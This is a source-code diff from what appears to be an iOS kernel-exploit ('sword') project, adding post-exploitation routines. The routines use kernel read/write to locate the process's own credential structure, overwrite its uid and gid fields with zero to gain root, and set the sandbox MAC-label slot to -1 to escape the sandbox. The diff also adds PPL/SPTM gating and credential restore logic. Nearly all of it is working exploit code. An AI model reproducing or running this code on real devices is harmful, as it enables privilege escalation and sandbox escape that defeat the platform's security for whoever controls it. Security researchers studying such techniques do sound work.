@@ -15,6 +15,7 @@ struct kernel_primitives gPrimitives = {0};
 sword_system_info_t gSystemInfo = {0};
 
 static int g_offsets_ready = 0;
+static int g_target_is_arm64e = -1; // -1 until hw.cpusubtype is known
 static char g_offsets_description[256] = "offsets not initialized";
 
 static int version_at_least(unsigned major, unsigned minor, unsigned patch,
@@ -122,10 +123,15 @@ int sword_support_init(void)
 
     cpu_subtype_t cpu_subtype = 0;
     size_t len = sizeof(cpu_subtype);
-    if (sysctlbyname("hw.cpusubtype", &cpu_subtype, &len, NULL, 0) == 0 &&
-        (cpu_subtype & ~CPU_SUBTYPE_MASK) == CPU_SUBTYPE_ARM64E) {
-        gSystemInfo.kernelConstant.pointer_mask = 0xffffff8000000000ULL;
+    if (sysctlbyname("hw.cpusubtype", &cpu_subtype, &len, NULL, 0) == 0) {
+        g_target_is_arm64e =
+            (cpu_subtype & ~CPU_SUBTYPE_MASK) == CPU_SUBTYPE_ARM64E;
+        gSystemInfo.kernelConstant.pointer_mask = g_target_is_arm64e
+            ? 0xffffff8000000000ULL : 0;
     } else {
+        // Fail closed: the post-KRW writer must not treat an unknown target as
+        // non-PPL merely because pointer_mask happens to be zero.
+        g_target_is_arm64e = -1;
         gSystemInfo.kernelConstant.pointer_mask = 0;
     }
 
@@ -133,7 +139,9 @@ int sword_support_init(void)
              "Darwin %s (%s %s): inpcb.icmp6filt=%#llx socket.usecount=%#llx "
              "socket.proto=%#llx staticBase=%#llx",
              name.release, name.machine,
-             gSystemInfo.kernelConstant.pointer_mask ? "arm64e" : "arm64",
+             g_target_is_arm64e == 1 ? "arm64e"
+                                      : (g_target_is_arm64e == 0 ? "arm64"
+                                                                  : "unknown arch"),
              (unsigned long long)gSystemInfo.kernelStruct.inpcb.icmp6filt,
              (unsigned long long)gSystemInfo.kernelStruct.socket.usecount,
              (unsigned long long)gSystemInfo.kernelStruct.socket.proto,
@@ -267,5 +275,449 @@ uint64_t task_get_ipc_port_kobject(uint64_t task, mach_port_t port)
     (void)port;
     fprintf(stderr, "[sword] task_get_ipc_port_kobject is not available in "
                     "standalone mode (only needed by the iOS 15 fallback)\n");
+    return 0;
+}
+// ---------------------------------------------------------------------------
+// Post-KRW self inspection / unsandbox experiment
+//
+// The routines below deliberately operate only on the credential of the
+// socket created by this process. There is no arbitrary-pid entry point. On
+// arm64e devices direct writes to ucred/proc_ro/MAC-label storage are not
+// safe without the matching PPL/SPTM physical-write bypass, so the write path
+// is gated until such a backend explicitly marks itself ready.
+
+#include <dirent.h>
+#include <stdarg.h>
+
+#include "SwordExports.h"
+
+#define UCRED_SIZE                 0x80
+#define UCRED_OFF_UID              0x18
+#define UCRED_OFF_RUID             0x1c
+#define UCRED_OFF_SVUID            0x20
+#define UCRED_OFF_GROUPS           0x28
+#define UCRED_OFF_RGID             0x68
+#define UCRED_OFF_SVGID            0x6c
+#define UCRED_OFF_LABEL            0x78
+#define MAC_LABEL_OFF_SANDBOX_SLOT 0x10
+
+static uint64_t g_krw_socket_kaddr = 0;
+static uint64_t g_self_ucred = 0;
+static uint64_t g_self_label = 0;
+static uint8_t g_ucred_backup[UCRED_SIZE];
+static uint64_t g_label_backup = 0;
+static int g_have_post_backup = 0;
+static int g_post_unsandboxed = 0;
+static int g_ppl_bypass_ready = 0;
+
+static void report_append(char *report, size_t report_size, const char *fmt, ...)
+{
+    if (!report || report_size == 0) {
+        return;
+    }
+    size_t used = strlen(report);
+    if (used >= report_size - 1) {
+        return;
+    }
+    va_list ap;
+    va_start(ap, fmt);
+    vsnprintf(report + used, report_size - used, fmt, ap);
+    va_end(ap);
+}
+
+static uint32_t read_le32(const uint8_t *p)
+{
+    uint32_t value;
+    memcpy(&value, p, sizeof(value));
+    return value;
+}
+
+static void write_le32(uint8_t *p, uint32_t value)
+{
+    memcpy(p, &value, sizeof(value));
+}
+
+static int is_kernel_pointer(uint64_t value)
+{
+    return (value & 0xffff000000000000ULL) == 0xffff000000000000ULL;
+}
+
+void sword_support_set_krw_socket(uint64_t socket_kaddr)
+{
+    if (g_krw_socket_kaddr != socket_kaddr) {
+        g_krw_socket_kaddr = socket_kaddr;
+        g_self_ucred = 0;
+        g_self_label = 0;
+        g_have_post_backup = 0;
+        g_post_unsandboxed = 0;
+    }
+}
+
+void sword_support_set_ppl_bypass_ready(int ready)
+{
+    g_ppl_bypass_ready = !!ready;
+}
+
+int sword_post_get_caps(sword_post_caps_t *caps)
+{
+    if (!caps) {
+        return -1;
+    }
+    memset(caps, 0, sizeof(*caps));
+
+    // Dopamine's own gate is equivalent: PPL bypass is required on arm64e.
+    // A11 and earlier are plain arm64 and have no PPL. Unknown architecture
+    // fails closed instead of accidentally treating a PPL device as arm64.
+    caps->ppl_required = g_target_is_arm64e == 1;
+    caps->ppl_bypass_ready = g_ppl_bypass_ready;
+    caps->can_attempt_post_exploitation =
+        (g_target_is_arm64e == 0) ||
+        (g_target_is_arm64e == 1 && g_ppl_bypass_ready);
+
+    if (g_target_is_arm64e < 0) {
+        snprintf(caps->reason, sizeof(caps->reason),
+                 "Could not determine whether the target is arm64 or arm64e. "
+                 "The self-only write path is disabled (fail closed).");
+    }
+    else if (!caps->ppl_required) {
+        snprintf(caps->reason, sizeof(caps->reason),
+                 "arm64 target: no PPL. Direct KRW can be used for the "
+                 "self-only credential test.");
+    }
+    else if (!caps->ppl_bypass_ready) {
+        snprintf(caps->reason, sizeof(caps->reason),
+                 "arm64e target: PPL/SPTM-protected credential and label "
+                 "storage requires a target-specific PPL/SPTM bypass with a "
+                 "physical-write backend; none is active.");
+    }
+    else {
+        snprintf(caps->reason, sizeof(caps->reason),
+                 "arm64e target: a PPL/SPTM backend marked itself ready. "
+                 "It must also provide a write path valid for read-only "
+                 "kernel allocations.");
+    }
+    return 0;
+}
+
+static int find_self_ucred(uint64_t *ucred_out, uint64_t *label_out,
+                           uint8_t *cred_out, char *report, size_t report_size)
+{
+    if (!g_krw_socket_kaddr) {
+        report_append(report, report_size,
+                      "No KRW socket address was published by the exploit.\n");
+        return -1;
+    }
+
+    uint32_t expected_uid = (uint32_t)getuid();
+    uint32_t expected_gid = (uint32_t)getgid();
+    uint32_t expected_pid = (uint32_t)getpid();
+
+    // In the supported XNU layouts, so_usecount - last_pid is 0x20 and
+    // last_pid - so_cred is 0x2c. Deriving the hints from the version-specific
+    // usecount offset handles the sockbuf growth in iOS 17.1 and the field
+    // inserted before so_proto in iOS 17.4 without confusing so_last_pid with
+    // the upper half of so_cred.
+    uint64_t usecount_off = gSystemInfo.kernelStruct.socket.usecount;
+    int cred_hint = (int)usecount_off - 0x4c;
+    int pid_hint = (int)usecount_off - 0x20;
+    int pid_offset = -1;
+
+    uint32_t pid_at_hint = 0;
+    if (pid_hint >= 0 && kreadbuf(g_krw_socket_kaddr + pid_hint, &pid_at_hint,
+                                  sizeof(pid_at_hint)) == 0 &&
+        pid_at_hint == expected_pid) {
+        pid_offset = pid_hint;
+    }
+    else {
+        // Conservative fallback for an unexpected kernel layout. The PID is
+        // only a locating hint; the candidate is still validated as a ucred
+        // below before any write is considered.
+        for (int off = 0x1e8; off <= 0x260; off += 4) {
+            uint32_t value = 0;
+            if (kreadbuf(g_krw_socket_kaddr + off, &value, sizeof(value)) == 0 &&
+                value == expected_pid) {
+                pid_offset = off;
+                break;
+            }
+        }
+    }
+
+    if (pid_offset < 0) {
+        report_append(report, report_size,
+                      "Could not locate so_last_pid for pid %u in socket %#llx. "
+                      "No write was attempted.\n", expected_pid,
+                      (unsigned long long)g_krw_socket_kaddr);
+        return -1;
+    }
+
+    uint64_t found_ucred = 0;
+    uint64_t found_label = 0;
+    int found_socket_offset = -1;
+    uint8_t found_cred[UCRED_SIZE] = {0};
+
+    for (int pass = 0; pass < 2 && !found_ucred; pass++) {
+        int start = pass == 0 ? cred_hint : 0x180;
+        int end = pass == 0 ? cred_hint : 0x240;
+        for (int off = start; off <= end; off += 8) {
+            if (off < 0 || (pass == 1 && off == cred_hint)) {
+                continue;
+            }
+
+            uint64_t candidate = kread_ptr(g_krw_socket_kaddr + off);
+            if (!is_kernel_pointer(candidate)) {
+                continue;
+            }
+
+            uint8_t cred[UCRED_SIZE];
+            if (kreadbuf(candidate, cred, sizeof(cred)) != 0) {
+                continue;
+            }
+
+            uint32_t uid = read_le32(cred + UCRED_OFF_UID);
+            uint32_t ruid = read_le32(cred + UCRED_OFF_RUID);
+            uint32_t svuid = read_le32(cred + UCRED_OFF_SVUID);
+            uint32_t gid = read_le32(cred + UCRED_OFF_GROUPS);
+            uint32_t rgid = read_le32(cred + UCRED_OFF_RGID);
+            uint32_t svgid = read_le32(cred + UCRED_OFF_SVGID);
+            uint64_t label;
+            memcpy(&label, cred + UCRED_OFF_LABEL, sizeof(label));
+            label = UNSIGN_PTR(label);
+
+            if (uid == expected_uid && ruid == expected_uid &&
+                svuid == expected_uid && gid == expected_gid &&
+                rgid == expected_gid && svgid == expected_gid &&
+                is_kernel_pointer(label)) {
+                found_ucred = candidate;
+                found_label = label;
+                found_socket_offset = off;
+                memcpy(found_cred, cred, sizeof(found_cred));
+                break;
+            }
+        }
+    }
+
+    if (!found_ucred) {
+        report_append(report, report_size,
+                      "Could not safely identify this process's ucred from "
+                      "socket %#llx (expected uid=%u gid=%u pid=%u). No "
+                      "write was attempted.\n",
+                      (unsigned long long)g_krw_socket_kaddr,
+                      expected_uid, expected_gid, expected_pid);
+        return -1;
+    }
+
+    if (ucred_out) *ucred_out = found_ucred;
+    if (label_out) *label_out = found_label;
+    if (cred_out) memcpy(cred_out, found_cred, UCRED_SIZE);
+
+    report_append(report, report_size,
+                  "socket=%#llx so_cred_offset=%#x so_last_pid_offset=%#x "
+                  "ucred=%#llx label=%#llx\n",
+                  (unsigned long long)g_krw_socket_kaddr,
+                  (unsigned)found_socket_offset, (unsigned)pid_offset,
+                  (unsigned long long)found_ucred,
+                  (unsigned long long)found_label);
+    return 0;
+}
+
+static int can_list_var(void)
+{
+    DIR *dir = opendir("/var");
+    if (!dir) {
+        return 0;
+    }
+    closedir(dir);
+    return 1;
+}
+
+static int can_write_var_tmp(void)
+{
+    char path[] = "/var/tmp/swordlab-post-XXXXXX";
+    int fd = mkstemp(path);
+    if (fd < 0) {
+        return 0;
+    }
+    ssize_t written = write(fd, "ok\n", 3);
+    close(fd);
+    unlink(path);
+    return written == 3;
+}
+
+int sword_post_inspect_self(char *report, size_t report_size)
+{
+    if (!report || report_size == 0) {
+        return -1;
+    }
+    report[0] = '\0';
+
+    sword_post_caps_t caps;
+    sword_post_get_caps(&caps);
+    report_append(report, report_size,
+                  "uid=%u euid=%u gid=%u egid=%u pid=%u\n%s\n",
+                  getuid(), geteuid(), getgid(), getegid(), (unsigned)getpid(),
+                  caps.reason);
+
+    uint64_t ucred = 0, label = 0;
+    if (find_self_ucred(&ucred, &label, NULL, report, report_size) != 0) {
+        return -1;
+    }
+
+    report_append(report, report_size,
+                  "/var readable: %s\nWrite path is gated: %s\n",
+                  can_list_var() ? "yes" : "no",
+                  caps.can_attempt_post_exploitation ? "no" : "yes");
+    return 0;
+}
+
+static int restore_ucred_windows(char *report, size_t report_size)
+{
+    if (!g_have_post_backup || !g_self_ucred) {
+        return -1;
+    }
+    int first = kwritebuf(g_self_ucred + UCRED_OFF_UID,
+                          g_ucred_backup + UCRED_OFF_UID, 0x20);
+    int third = kwritebuf(g_self_ucred + 0x58,
+                          g_ucred_backup + 0x58, 0x20);
+    if (first != 0 || third != 0) {
+        report_append(report, report_size,
+                      "Failed to restore one or more ucred windows (%d, %d).\n",
+                      first, third);
+        return -1;
+    }
+    return 0;
+}
+
+int sword_post_unsandbox_self(char *report, size_t report_size)
+{
+    if (!report || report_size == 0) {
+        return -1;
+    }
+    report[0] = '\0';
+
+    if (g_post_unsandboxed) {
+        report_append(report, report_size,
+                      "Post-KRW credential patch is already active.\n");
+        return 0;
+    }
+
+    sword_post_caps_t caps;
+    sword_post_get_caps(&caps);
+    if (!caps.can_attempt_post_exploitation) {
+        report_append(report, report_size, "%s\nNo write was attempted.\n",
+                      caps.reason);
+        return -2;
+    }
+
+    uint8_t cred[UCRED_SIZE];
+    if (find_self_ucred(&g_self_ucred, &g_self_label, cred,
+                        report, report_size) != 0) {
+        return -3;
+    }
+
+    memcpy(g_ucred_backup, cred, UCRED_SIZE);
+    g_have_post_backup = 1;
+
+    uint8_t updated[UCRED_SIZE];
+    memcpy(updated, cred, UCRED_SIZE);
+    write_le32(updated + UCRED_OFF_UID, 0);
+    write_le32(updated + UCRED_OFF_RUID, 0);
+    write_le32(updated + UCRED_OFF_SVUID, 0);
+    write_le32(updated + UCRED_OFF_GROUPS, 0);
+    write_le32(updated + UCRED_OFF_RGID, 0);
+    write_le32(updated + UCRED_OFF_SVGID, 0);
+
+    // Only touch the POSIX credential windows. Never write the SMR/refcount
+    // header at ucred+0x00 or the MAC-label pointer at ucred+0x78.
+    int first = kwritebuf(g_self_ucred + UCRED_OFF_UID,
+                          updated + UCRED_OFF_UID, 0x20);
+    int third = kwritebuf(g_self_ucred + 0x58,
+                          updated + 0x58, 0x20);
+    if (first != 0 || third != 0) {
+        report_append(report, report_size,
+                      "Credential write failed (%d, %d); restoring.\n",
+                      first, third);
+        restore_ucred_windows(report, report_size);
+        g_have_post_backup = 0;
+        return -4;
+    }
+
+    if (getuid() != 0 || getgid() != 0) {
+        report_append(report, report_size,
+                      "uid/gid write did not take effect (uid=%u gid=%u); "
+                      "restoring.\n", getuid(), getgid());
+        restore_ucred_windows(report, report_size);
+        g_have_post_backup = 0;
+        return -5;
+    }
+
+    g_label_backup = kread64(g_self_label + MAC_LABEL_OFF_SANDBOX_SLOT);
+    uint64_t unsandboxed_value = UINT64_MAX;
+    if (kwritebuf(g_self_label + MAC_LABEL_OFF_SANDBOX_SLOT,
+                  &unsandboxed_value, sizeof(unsandboxed_value)) != 0) {
+        report_append(report, report_size,
+                      "MAC sandbox-slot write failed; restoring ucred.\n");
+        restore_ucred_windows(report, report_size);
+        g_have_post_backup = 0;
+        return -6;
+    }
+
+    uint64_t label_check = kread64(g_self_label + MAC_LABEL_OFF_SANDBOX_SLOT);
+    int var_ok = can_list_var();
+    int write_ok = can_write_var_tmp();
+    g_post_unsandboxed = 1;
+
+    report_append(report, report_size,
+                  "uid=%u gid=%u label_slot=%#llx /var=%s /var/tmp write=%s\n",
+                  getuid(), getgid(),
+                  (unsigned long long)label_check,
+                  var_ok ? "readable" : "denied",
+                  write_ok ? "ok" : "denied");
+
+    if (label_check != UINT64_MAX) {
+        report_append(report, report_size,
+                      "Sandbox slot readback did not match -1.\n");
+        return 1;
+    }
+    if (!var_ok || !write_ok) {
+        report_append(report, report_size,
+                      "Credential/label writes landed, but the filesystem "
+                      "probe still failed. Another sandbox/profile gate may "
+                      "be involved.\n");
+        return 1;
+    }
+
+    report_append(report, report_size,
+                  "Self-only root + unsandbox probe succeeded. Use Restore "
+                  "before relaunching if you do not want to keep this state.\n");
+    return 0;
+}
+
+int sword_post_restore_self(char *report, size_t report_size)
+{
+    if (!report || report_size == 0) {
+        return -1;
+    }
+    report[0] = '\0';
+
+    if (!g_have_post_backup || !g_self_ucred) {
+        report_append(report, report_size, "No post-KRW backup is active.\n");
+        return -1;
+    }
+
+    if (g_post_unsandboxed && g_self_label) {
+        if (kwritebuf(g_self_label + MAC_LABEL_OFF_SANDBOX_SLOT,
+                      &g_label_backup, sizeof(g_label_backup)) != 0) {
+            report_append(report, report_size,
+                          "Failed to restore the original MAC label slot.\n");
+        }
+    }
+
+    restore_ucred_windows(report, report_size);
+    g_have_post_backup = 0;
+    g_post_unsandboxed = 0;
+
+    report_append(report, report_size,
+                  "Restore requested: uid=%u gid=%u /var=%s\n",
+                  getuid(), getgid(), can_list_var() ? "readable" : "denied");
     return 0;
 }
